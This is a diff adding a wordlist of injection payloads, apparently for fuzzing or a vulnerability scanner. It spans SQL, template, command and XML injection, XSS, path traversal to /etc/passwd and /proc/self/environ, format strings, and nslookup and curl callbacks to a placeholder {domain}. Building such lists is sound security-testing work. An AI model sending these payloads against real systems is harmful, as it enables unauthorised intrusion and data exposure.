@@ -1,0 +1,354 @@
+'
+"
+`
+\
+;
+--
+#
+)
+(
+'"
+"'
+'--
+' OR '1'='1
+" OR "1"="1
+1 OR 1=1
+1' AND '1'='1
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+#{7*7}
+{base}'
+{base}"
+{base}<
+{base}>
+{base}%00
+{base}\
+{base};
+{base}|
+{base}&
+<
+>
+<>
+</
+%
+%00
+%0d%0a
+%0a
+%0d
+%00%00
+../
+..\
+../../../../etc/passwd
+..\..\..\..\windows\win.ini
+/etc/passwd
+C:\Windows\win.ini
+"><svg onload=alert(1)>
+'><img src=x onerror=alert(1)>
+<script>alert(1)</script>
+javascript:alert(1)
+%s%s%s%s
+%n%n%n
+%x%x%x%x
+0
+1
+-1
+2147483647
+2147483648
+-2147483649
+4294967296
+99999999999999999999
+0.0
+-0
+1e309
+NaN
+Infinity
+true
+false
+null
+undefined
+[]
+{}
+[null]
+{"a":null}
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+ 
+	
+%20
++
+%2b
+%27
+%22
+%3c
+%3e
+|id
+;id
+&id
+`id`
+$(id)
+|| id
+&& id
+| echo test
+; echo test
+`echo test`
+$(echo test)
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+</script><script>alert(1)</script>
+<img src=x onerror=alert(1)>
+"><img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<body onload=alert(1)>
+<iframe src="javascript:alert(1)"></iframe>
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+<details open ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+<video><source onerror=alert(1)>
+<audio src onerror=alert(1)>
+<marquee onstart=alert(1)>
+<math><mtext></mtext></math>
+" onmouseover="alert(1)
+' onmouseover='alert(1)
+" autofocus onfocus="alert(1)
+' autofocus onfocus='alert(1)
+" onfocus=alert(1) autofocus x="
+JaVaScRiPt:alert(1)
+javascript:alert`1`
+data:text/html,<script>alert(1)</script>
+&#106;avascript:alert(1)
+'-alert(1)-'
+"-alert(1)-"
+';alert(1);//
+";alert(1);//
+\';alert(1);//
+</script><svg onload=alert(1)>
+${alert(1)}
+`-alert(1)-`
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<ScRiPt>alert(1)</ScRiPt>
+<img src="x" onerror="alert(1)">
+<img/src=x/onerror=alert(1)>
+<a href="javascript:alert(1)">x</a>
+<style>@import 'javascript:alert(1)';</style>
+<link rel=stylesheet href="javascript:alert(1)">
+<base href="javascript:alert(1)//">
+<form action="javascript:alert(1)"><input type=submit>
+%3Cscript%3Ealert(1)%3C/script%3E
+%22%3E%3Cscript%3Ealert(1)%3C/script%3E
+\u003cscript\u003ealert(1)\u003c/script\u003e
+&lt;script&gt;alert(1)&lt;/script&gt;
+{{constructor.constructor('alert(1)')()}}
+<xss id=x tabindex=1 onfocus=alert(1)></xss>
+<svg><script>alert(1)</script></svg>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+../etc/passwd
+../../etc/passwd
+../../../etc/passwd
+../../../../../etc/passwd
+../../../../../../etc/passwd
+../../../../../../../../etc/passwd
+../../../../../../../../../../etc/passwd
+....//....//....//....//etc/passwd
+..././..././..././..././etc/passwd
+..%2f..%2f..%2f..%2fetc%2fpasswd
+%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+..%252f..%252f..%252f..%252fetc%252fpasswd
+%252e%252e/%252e%252e/%252e%252e/etc/passwd
+..%c0%af..%c0%af..%c0%af..%c0%afetc/passwd
+..%c1%9c..%c1%9c..%c1%9cetc/passwd
+..\/..\/..\/..\/etc/passwd
+../../../../etc/passwd%00
+../../../../etc/passwd%00.png
+../../../../etc/passwd%00.jpg
+file:///etc/passwd
+file://localhost/etc/passwd
+/etc/passwd%00
+....\....\....\....\etc\passwd
+/var/www/../../etc/passwd
+/./etc/passwd
+//etc/passwd
+/etc//passwd
+/etc/./passwd
+/../../../../etc/passwd
+/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+/..;/..;/..;/etc/passwd
+..;/..;/..;/etc/passwd
+../../../../windows/win.ini
+..%5c..%5c..%5c..%5cwindows%5cwin.ini
+..%255c..%255c..%255cwindows%255cwin.ini
+%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5cwin.ini
+C:/Windows/win.ini
+c:\windows\win.ini
+\windows\win.ini
+/windows/win.ini
+..\..\..\..\windows\win.ini%00
+file:///c:/windows/win.ini
+....//....//....//....//windows/win.ini
+..%c0%af..%c0%af..%c0%af..%c0%afwindows/win.ini
+/proc/self/environ
+../../../../proc/self/environ
+/proc/version
+../../../../proc/version
+../../../../etc/hosts
+../../../../etc/issue
+{{7*'7'}}
+{{ 7*7 }}
+${{7*7}}
+*{7*7}
+@(7*7)
+%{7*7}
+{7*7}
+{{=7*7}}
+{{= 7*7 }}
+<%= 7*'7' %>
+<% 7*7 %>
+<#assign x=7*7>${x}
+${"7"*7}
+[[${7*7}]]
+[[7*7]]
+{%= 7*7 %}
+{% 7*7 %}
+{{7*7}}[[7*7]]
+${7*7}#{7*7}%{7*7}
+{{"7"*7}}
+{{'a'.toUpperCase()}}
+${"a".toUpperCase()}
+#set($x=7*7)$x
+{$smarty.version}
+{{config}}
+{{self}}
+{{request}}
+${{<%[%'"}}%\
+<%='a'.upcase%>
+{
+}
+[
+]
+{"a":
+{"a":1
+{"a":1,}
+{'a':1}
+{"a":1}}
+[1,]
+[1,2
+"\
+"\u
+"\ud800"
+{"a":"\x"}
+{"__proto__":{}}
+{"constructor":{"prototype":{}}}
+[[[[[[[[[[[[[[[[[[[[[[[[[[[[[[]]]]]]]]]]]]]]]]]]]]]]]]]]]]]
+{"a":{"a":{"a":{"a":{"a":{"a":{"a":{"a":{}}}}}}}}}
+{"a":1e999}
+{"a":-}
+{"a":.5}
+{"a":01}
+{"a":NaN}
+<a
+<a>
+<a></b>
+</a>
+<a b=>
+<a b='>
+<?xml
+<?xml version="1.0"?>
+<?xml version="1.0"?><a/>
+<?xml version="9.9"?><a/>
+<?xml version="1.0" encoding="nope"?><a/>
+<![CDATA[x]]>
+<a><![CDATA[x</a>
+<!-- x
+<!DOCTYPE a>
+<!DOCTYPE a [<!ENTITY x "test">]><a>&x;</a>
+<!DOCTYPE a [<!ENTITY x "&x;">]><a>&x;</a>
+<a>&unknown;</a>
+<a>&#0;</a>
+<a xmlns:x="" x:y="1"/>
+<a:b xmlns:a="urn:x"/>
+<a><a><a><a><a><a><a><a><a><a></a></a></a></a></a></a></a></a></a></a>
+<root>{base}</root>
+<a>{base}</a>
+{"a":"{base}"}
+["{base}"]
+%s
+%s%s%s%s%s%s%s%s
+%x
+%08x
+%08x.%08x.%08x.%08x
+%p
+%p%p%p%p
+%n
+%n%n%n%n
+%d
+%.1000d
+%99999999s
+%1$s
+%2$s%3$s
+%1$n
+%c
+%u
+%hn
+%ld
+%lld
+%*d
+%(a)s
+%(a)d
+%{a}
+{0}
+{1}
+{0}{1}{2}
+{a}
+{{0}}
+${0}
+$0
+$1
+$$
+\x00
+%%
+%%s
+%5$s
+%10$s
+%s%n
+{domain}
+http://{domain}/
+https://{domain}/
+//{domain}/
+\\{domain}\x
+ftp://{domain}/
+http://{domain}:8080/
+http://user@{domain}/
+http://{domain}#@example.com/
+http://example.com@{domain}/
+http://{domain}/x?a=1
+foo@{domain}
+"foo"@{domain}
+foo+bar@{domain}
+foo@[{domain}]
+<img src="http://{domain}/">
+<script src="//{domain}/x.js"></script>
+<link rel=stylesheet href="//{domain}/x.css">
+<iframe src="//{domain}/"></iframe>
+<a href="//{domain}/">x</a>
+"><img src=//{domain}/>
+<!DOCTYPE a [<!ENTITY x SYSTEM "http://{domain}/">]><a>&x;</a>
+<!DOCTYPE a [<!ENTITY % x SYSTEM "http://{domain}/"> %x;]><a/>
+<a xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include href="http://{domain}/"/></a>
+|nslookup {domain}
+;nslookup {domain}
+&nslookup {domain}
+`nslookup {domain}`
+$(nslookup {domain})
+|| nslookup {domain}
+&& nslookup {domain}
+|curl http://{domain}/
+;curl http://{domain}/
+$(curl http://{domain}/)
+`curl http://{domain}/`
+{{7*7}}.{domain}
+a.{domain}
+www.{domain}
+Host: {domain}
